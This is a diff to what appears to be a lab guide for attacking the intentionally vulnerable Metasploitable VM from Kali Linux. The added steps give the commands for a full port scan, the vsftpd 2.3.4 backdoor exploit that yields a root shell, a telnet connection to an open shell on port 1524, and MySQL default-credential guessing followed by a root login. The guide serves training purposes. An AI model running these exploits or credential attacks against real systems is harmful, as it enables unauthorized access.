@@ -24,11 +24,54 @@
 ## Assessing Vulnerabilities:
 ### Metasploit on Metasploitable
 * Open up the metasploit console in terminal on our Kali Linux box by typing `msfconsole`
-* Next, run a simple port scan on our target with the following command(192.168.1.83 is my target's IP. Switch with yours):
+* Next, run a simple **port scan** on our target with the following command(192.168.1.83 is my target's IP. Switch with yours):
 ```
 db_nmap -v -T4 -PA -sV --version-all --osscan-guess -A -sS -p 1-65535 192.168.1.83
 ```
-* Now, we can see the list of open ports by typing `services`.
+* Now, we can see the list of open ports by typing `services`. We can check the open ports for vulnerabilities and potentially gain access to the system.
+* A few open ports that are exploitable are ports 21, 1524, and 3306. These are not the only exploitable ports.
+* We can either use Google or Metasploit's internal system to look for an exploit for each port.
+* For **port 21 (vsftpd 2.3.4)** we can do the following:
+```
+search vsftpd
+```
+* We can now use the shown exploit by typing the following:
+```
+use exploit/unix/ftp/vsftpd_234_backdoor
+```
+* We need to now configure the exploit to work on our target machine. Use `info` command to look at the variables and type the following:
+```
+set RHOST 192.168.1.83(TARGET IP)
+set RPORT 21
+run
+```
+* We now have an open shell as the root user
+* For **port 1524** we can use google to find an exploit and type the following:
+```
+telnet 192.168.1.83(TARGET IP) 1524
+```
+* We now have an open telnet shell into our target machine
+* For **port 3306 (MYSQL 5.0.5.1)** we can do the following:
+```
+search MYSQL 5.0.5.1
+```
+* A few exploits came up and I decided to use the one below:
+```
+use scanner/mysql/mysql_login
+set RHOST 192.168.1.83(TARGET IP)
+set RPORT 3306
+set USERNAME root
+set USER_AS_PASS true
+set BLANK_PASSWORDS true
+run
+```
+* This will attempt to login to MYSQL with default root username with a blank password or with root as the password.
+* If this didn't work we could have created a password file and used that to test many default passwords at once.
+* The output shows us that the username is root and there is no password.
+* We can now run the following:
+```
+MySQL -h 192.168.1.83(TARGET IP) -u root
+```
 
 ### BurpSuite
 
